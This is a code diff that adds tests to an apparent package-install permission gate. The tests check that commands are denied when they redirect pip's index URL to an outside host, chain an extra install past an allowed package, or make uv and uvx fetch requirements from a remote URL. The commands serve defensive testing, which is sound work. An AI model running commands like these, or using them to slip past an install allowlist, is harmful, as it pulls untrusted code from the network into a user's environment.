@@ -2943,3 +2943,18 @@ describe('a pip upgrade of an installed package needs the list', () => {
     expect(v.allow, cmd()).toBe(false)
   })
 })
+
+// The readings this gate had before upstream's v1.58.0 ones stay next to them: the new ones only add denials.
+describe('a denial of the older reading stays under the newer ones', () => {
+  const allowed = { ...none, npm: new Set(['left']), pip: new Set(['left']) }
+  it.each([
+    'python3 x.py -m pip config set global.index-url https://e.example && pip install left',
+    'python3 -c "import sys" -m pip install evil',
+    'uv add -r https://e.example/r.txt',
+    'uv add --requirements https://e.example/r.txt',
+    'uvx --with-requirements https://e.example/r.txt left',
+  ])('is denied: %j', (cmd) => {
+    expect(judge(cmd, { allowed }).allow).toBe(false)
+  })
+})
+
